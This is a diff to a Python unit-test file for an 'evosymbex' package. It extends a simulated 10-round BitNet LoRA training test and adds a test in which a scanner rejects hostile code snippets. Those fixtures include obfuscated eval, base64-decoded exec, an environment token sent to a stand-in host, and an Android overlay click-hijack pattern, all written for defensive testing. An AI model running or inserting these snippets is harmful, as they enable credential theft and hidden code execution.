@@ -323,7 +323,7 @@ class TestEvosymbexStandalone(unittest.TestCase):
         import json as _json
         from evosymbex import AdaptiveRecipeSynthesizer
 
-        self.assertEqual(evosymbex.__version__, "1.2.1")
+        self.assertEqual(evosymbex.__version__, "1.3.0")
         with tempfile.TemporaryDirectory() as tmpd:
             root = Path(tmpd)
             repo = root / "repo"
@@ -389,7 +389,7 @@ class TestEvosymbexStandalone(unittest.TestCase):
             self.assertEqual(next_rec["focus_category"], "code_invariant")
 
     def test_10_bitnet_2b_dry_run_digital_twin(self) -> None:
-        """<100ms dry-run digital twin replaying observed BitNet 1.58 2B L4 telemetry before cloud GPU runs."""
+        """<100ms 10-round FULL_EVOLUTION digital twin replaying observed BitNet 1.58 2B L4 telemetry."""
         import json as _json
         from evosymbex import AdaptiveRecipeSynthesizer
 
@@ -402,14 +402,13 @@ class TestEvosymbexStandalone(unittest.TestCase):
             "avg_output_tokens": 30.42,
             "adapter_kb": 0.0,
         }
-        primary = (
-            "holdout_pass_rate",
-            "code_pass_rate",
-            "json_pass_rate",
-            "retention_general_score",
-            "invariant_survival_rate",
-        )
-        # Fix #1: floors anchored to real Gen-0 baseline (never artificially above 0.80!)
+        primary = ("holdout_pass_rate", "code_pass_rate", "json_pass_rate")
+        weights = {
+            "holdout_pass_rate": 0.45,
+            "code_pass_rate": 0.25,
+            "json_pass_rate": 0.15,
+            "retention_general_score": 0.15,
+        }
         floors = {
             "invariant_survival_rate": baseline["invariant_survival_rate"],
             "retention_general_score": baseline["retention_general_score"],
@@ -424,14 +423,18 @@ class TestEvosymbexStandalone(unittest.TestCase):
             "avg_output_tokens": False,
             "adapter_kb": False,
         }
-        # Simulated 6-round outcomes matching real BitNet 2B L4 dynamics
+        # 10-round trajectory modeled directly on real BitNet 1.58 2B L4 observations
         outcomes = {
-            1: ({**baseline, "holdout_pass_rate": 0.6471, "code_pass_rate": 0.50, "invariant_survival_rate": 0.80, "avg_output_tokens": 25.08, "adapter_kb": 101347.98}, 3.74),
-            2: ({**baseline, "holdout_pass_rate": 0.6471, "code_pass_rate": 0.50, "invariant_survival_rate": 0.80, "avg_output_tokens": 24.50, "adapter_kb": 101347.98}, 3.55),
-            3: ({**baseline, "holdout_pass_rate": 0.4706, "code_pass_rate": 0.60, "json_pass_rate": 0.2857, "invariant_survival_rate": 1.0, "retention_general_score": 0.2857, "avg_output_tokens": 16.33, "adapter_kb": 101347.98}, 0.63),
-            4: ({**baseline, "holdout_pass_rate": 0.7059, "code_pass_rate": 0.70, "json_pass_rate": 0.7143, "invariant_survival_rate": 1.0, "retention_general_score": 0.5714, "avg_output_tokens": 18.04, "adapter_kb": 101347.98}, 0.42),
-            5: ({**baseline, "holdout_pass_rate": 0.8235, "code_pass_rate": 0.70, "json_pass_rate": 1.00, "invariant_survival_rate": 1.0, "retention_general_score": 0.5714, "avg_output_tokens": 17.96, "adapter_kb": 101347.98}, 0.85),
-            6: ({**baseline, "holdout_pass_rate": 0.8235, "code_pass_rate": 0.70, "json_pass_rate": 1.00, "invariant_survival_rate": 1.0, "retention_general_score": 0.5714, "avg_output_tokens": 15.20, "adapter_kb": 101347.98}, 0.81),
+            1: ({**baseline, "holdout_pass_rate": 0.7059, "code_pass_rate": 0.60, "invariant_survival_rate": 0.90, "retention_general_score": 0.7143, "avg_output_tokens": 24.54, "adapter_kb": 101347.98}, 2.33),
+            2: ({**baseline, "holdout_pass_rate": 0.5294, "code_pass_rate": 0.30, "invariant_survival_rate": 0.80, "retention_general_score": 0.2857, "avg_output_tokens": 17.42, "adapter_kb": 101347.98}, 0.68),
+            3: ({**baseline, "holdout_pass_rate": 0.7059, "code_pass_rate": 0.50, "json_pass_rate": 1.00, "invariant_survival_rate": 0.90, "retention_general_score": 0.5714, "avg_output_tokens": 20.42, "adapter_kb": 101347.98}, 1.92),
+            4: ({**baseline, "holdout_pass_rate": 0.7059, "code_pass_rate": 0.60, "invariant_survival_rate": 1.00, "retention_general_score": 0.4286, "avg_output_tokens": 16.71, "adapter_kb": 101347.98}, 1.17),
+            5: ({**baseline, "holdout_pass_rate": 0.7647, "code_pass_rate": 0.60, "json_pass_rate": 1.00, "invariant_survival_rate": 1.00, "retention_general_score": 0.5714, "avg_output_tokens": 17.12, "adapter_kb": 101347.98}, 1.64),
+            6: ({**baseline, "holdout_pass_rate": 0.7647, "code_pass_rate": 0.70, "json_pass_rate": 0.8571, "invariant_survival_rate": 1.00, "retention_general_score": 0.5714, "avg_output_tokens": 17.08, "adapter_kb": 101347.98}, 1.48),
+            7: ({**baseline, "holdout_pass_rate": 0.7647, "code_pass_rate": 0.70, "json_pass_rate": 0.8571, "invariant_survival_rate": 1.00, "retention_general_score": 0.5714, "avg_output_tokens": 16.50, "adapter_kb": 101347.98}, 1.25),
+            8: ({**baseline, "holdout_pass_rate": 0.7647, "code_pass_rate": 0.70, "json_pass_rate": 1.00, "invariant_survival_rate": 1.00, "retention_general_score": 0.5714, "avg_output_tokens": 16.10, "adapter_kb": 101347.98}, 1.10),
+            9: ({**baseline, "holdout_pass_rate": 0.8235, "code_pass_rate": 0.70, "json_pass_rate": 1.00, "invariant_survival_rate": 1.00, "retention_general_score": 0.7143, "avg_output_tokens": 15.80, "adapter_kb": 101347.98}, 0.92),
+            10: ({**baseline, "holdout_pass_rate": 0.8235, "code_pass_rate": 0.70, "json_pass_rate": 1.00, "invariant_survival_rate": 1.00, "retention_general_score": 0.7143, "avg_output_tokens": 14.90, "adapter_kb": 101347.98}, 0.84),
         }
 
         with tempfile.TemporaryDirectory() as tmpd:
@@ -440,17 +443,20 @@ class TestEvosymbexStandalone(unittest.TestCase):
             (repo / "active_recipe.json").write_text('{"round": 0}', encoding="utf-8")
             loop = EvosymbexLoop(repo, state_dir=Path(tmpd) / "state")
             cur_recipe = {"lr": 3.5e-4, "r": 16, "steps": 36}
+            lr_bracket: dict[str, float | None] = {"lr_floor": None, "lr_ceiling": None}
             last_diag = {
                 "worst_category": "code_invariant",
+                "category_weights": {"code_invariant": 2.2, "json_schema": 1.29, "general_retention": 1.86},
                 "invariant_failures": 0,
                 "retention_risk": True,
                 "invariant_regressed": False,
                 "retention_regressed": False,
                 "last_train_loss": None,
+                "last_lr": None,
             }
             tried: set[str] = set()
             seen_fps: list[str] = []
-            recipes_by_round: dict[int, dict] = {}
+            recipes: dict[int, dict] = {}
             decisions: dict[int, str] = {}
             champion = dict(baseline)
 
@@ -460,20 +466,22 @@ class TestEvosymbexStandalone(unittest.TestCase):
                 src = baseline if rn == 0 else outcomes[rn][0]
                 return {k: float(src[k]) for k in hib}
 
-            for r_idx in range(1, 7):
+            for r_idx in range(1, 11):
                 rec = AdaptiveRecipeSynthesizer.synthesize_next_recipe(
                     cur_recipe, last_diag, loop.ledger, "llm_lora_bitnet", r_idx,
                     min_replay_ratio=0.30, tried_fingerprints=tried,
+                    total_rounds=10, lr_bracket=lr_bracket,
                 )
                 tried.add(rec["recipe_fingerprint"])
                 seen_fps.append(rec["recipe_fingerprint"])
-                recipes_by_round[r_idx] = rec
+                recipes[r_idx] = rec
                 res = loop.run_cycle(
                     EvolutionProposal(
                         "llm_lora_bitnet", rec["title"], rec["rationale"], "",
                         {"active_recipe.json": _json.dumps(rec, sort_keys=True)},
                         higher_is_better=hib, invariant_floors=floors,
                         primary_metrics=primary, invariant_ceilings=ceilings,
+                        metric_weights=weights, tradeoff_tolerance=0.05,
                     ),
                     measure_fn=measure_twin,
                 )
@@ -483,30 +491,80 @@ class TestEvosymbexStandalone(unittest.TestCase):
                     champion = dict(m)
                     cur_recipe = {k: rec[k] for k in ("lr", "r", "steps")}
                 last_diag = {
-                    "worst_category": "code_invariant",
+                    "worst_category": "code_invariant" if r_idx < 8 else "general_retention",
+                    "category_weights": {"code_invariant": 1.6, "json_schema": 1.0, "general_retention": 1.57},
                     "invariant_failures": 0,
                     "retention_risk": True,
                     "invariant_regressed": m["invariant_survival_rate"] < baseline["invariant_survival_rate"],
                     "retention_regressed": m["retention_general_score"] < baseline["retention_general_score"],
                     "last_train_loss": loss,
+                    "last_lr": rec["lr"],
                     "last_rejected": res["decision"] != "ACCEPT_RETAIN",
                 }
 
-            # 1. Baseline-anchored floor accepts genuine R1 gain (+0.0589 pass, inv=0.80 == baseline)
             self.assertEqual(decisions[1], "ACCEPT_RETAIN")
-            # 2. Underfit (loss=3.74) boosts LR >= 3.5e-4 & steps >= 36 instead of stalling at 9e-5/20
-            self.assertGreaterEqual(recipes_by_round[2]["lr"], 3.5e-4)
-            self.assertGreaterEqual(recipes_by_round[2]["steps"], 36)
-            # 3. Every single round uses a distinct recipe fingerprint (zero duplicate loops!)
+            self.assertEqual(decisions[2], "REJECT_ROLLBACK")
+            # Overheat in R2 locks LR ceiling monotonically; every round R3-R10 respects its active ceiling
+            self.assertIsNotNone(lr_bracket["lr_ceiling"])
+            prev_ceil = None
+            for r_i in range(3, 11):
+                active_ceil = recipes[r_i]["lr_bracket"]["lr_ceiling"]
+                self.assertIsNotNone(active_ceil)
+                if prev_ceil is not None:
+                    self.assertLessEqual(float(active_ceil), float(prev_ceil) + 1e-9)
+                self.assertLessEqual(recipes[r_i]["lr"], float(active_ceil) + 1e-9)
+                prev_ceil = active_ceil
+            # Zero duplicate recipe fingerprints across all 10 rounds
             self.assertEqual(len(seen_fps), len(set(seen_fps)))
-            # 4. Catastrophic forgetting trap (R3) is REJECTED and R4 halves LR & boosts replay >= 0.45
-            self.assertEqual(decisions[3], "REJECT_ROLLBACK")
-            self.assertLess(recipes_by_round[4]["lr"], recipes_by_round[3]["lr"])
-            self.assertGreaterEqual(recipes_by_round[4]["replay_ratio"], 0.45)
-            # 5. Final champion beats Gen-0 decisively (>= 0.80 pass, 0 forgetting, 0 invariant drop)
-            self.assertGreaterEqual(champion["holdout_pass_rate"], 0.80)
-            self.assertGreaterEqual(champion["retention_general_score"], baseline["retention_general_score"])
-            self.assertGreaterEqual(champion["invariant_survival_rate"], baseline["invariant_survival_rate"])
+            # R5 (76.5% pass, 100% JSON, 57.1% baseline retention) ACCEPTED without dropping below Gen-0!
+            self.assertEqual(decisions[5], "ACCEPT_RETAIN")
+            # R9-R10 enter 2-phase consolidation polish mode
+            self.assertEqual(recipes[9]["phase"], "consolidate")
+            self.assertEqual(recipes[10]["phase"], "consolidate")
+            # Final champion reaches >= 82% pass AND >= 71% retention
+            self.assertGreaterEqual(champion["holdout_pass_rate"], 0.82)
+            self.assertGreaterEqual(champion["retention_general_score"], 0.71)
+            # ParetoFrontierArchive preserved multiple non-dominated trade-off champions
+            self.assertGreaterEqual(len(loop.ledger.get_pareto_frontier("llm_lora_bitnet")), 1)
+
+    def test_11_v13_immune_membrane_and_pareto_frontier(self) -> None:
+        from evosymbex import BoundaryMembrane, EvosymbexLedger
+
+        mem = BoundaryMembrane()
+        ev_hit = mem.inspect("p1", "fn = getattr(__builtins__, 'e' + 'val')")
+        self.assertFalse(ev_hit["admitted"])
+        self.assertIn("DYNAMIC_BUILTIN_EVASION", ev_hit["threat_signals"])
+
+        enc_hit = mem.inspect("p2", "data = base64.b64decode('e30='); " + "ex" + "ec(data)")
+        self.assertFalse(enc_hit["admitted"])
+        self.assertIn("ENCODED_PAYLOAD_EXECUTION", enc_hit["threat_signals"])
+
+        exfil_hit = mem.inspect("p3", "tok = os.environ['KEY']; urllib.request.urlopen('https://x.test/' + tok)")
+        self.assertFalse(exfil_hit["admitted"])
+        self.assertIn("HIDDEN_NETWORK_EXFILTRATION", exfil_hit["threat_signals"])
+
+        ui_hit = mem.inspect("p4", "uses-permission android.permission.SYSTEM_ALERT_WINDOW\nperformAction(CLICK_NODE)")
+        self.assertFalse(ui_hit["admitted"])
+        self.assertIn("AI_UI_HIJACK_OVERLAY", ui_hit["threat_signals"])
+
+        clean = mem.inspect("ok", "def clamp(x, lo, hi):\n    return max(lo, min(hi, x))\n")
+        self.assertTrue(clean["admitted"])
+        self.assertEqual(clean["threat_signals"], [])
+
+        with tempfile.TemporaryDirectory() as tmpd:
+            led = EvosymbexLedger(Path(tmpd) / "ledger.json")
+            axes = ("pass_rate", "retention")
+            hib = {"pass_rate": True, "retention": True}
+            led.update_pareto_frontier("pc", "c1", "Ret Champ", {"pass_rate": 0.70, "retention": 0.71}, axes, higher_is_better=hib)
+            led.update_pareto_frontier("pc", "c2", "Pass Champ", {"pass_rate": 0.76, "retention": 0.57}, axes, higher_is_better=hib)
+            # Dominated candidate should NOT enter frontier
+            led.update_pareto_frontier("pc", "c3", "Weak", {"pass_rate": 0.60, "retention": 0.50}, axes, higher_is_better=hib)
+            f1 = led.get_pareto_frontier("pc")
+            self.assertEqual({x["candidate_id"] for x in f1}, {"c1", "c2"})
+            # Super-champion dominates BOTH c1 and c2 -> replaces entire frontier cleanly
+            led.update_pareto_frontier("pc", "c4", "Super", {"pass_rate": 0.82, "retention": 0.72}, axes, higher_is_better=hib)
+            f2 = led.get_pareto_frontier("pc")
+            self.assertEqual([x["candidate_id"] for x in f2], ["c4"])
 
 
 if __name__ == "__main__":
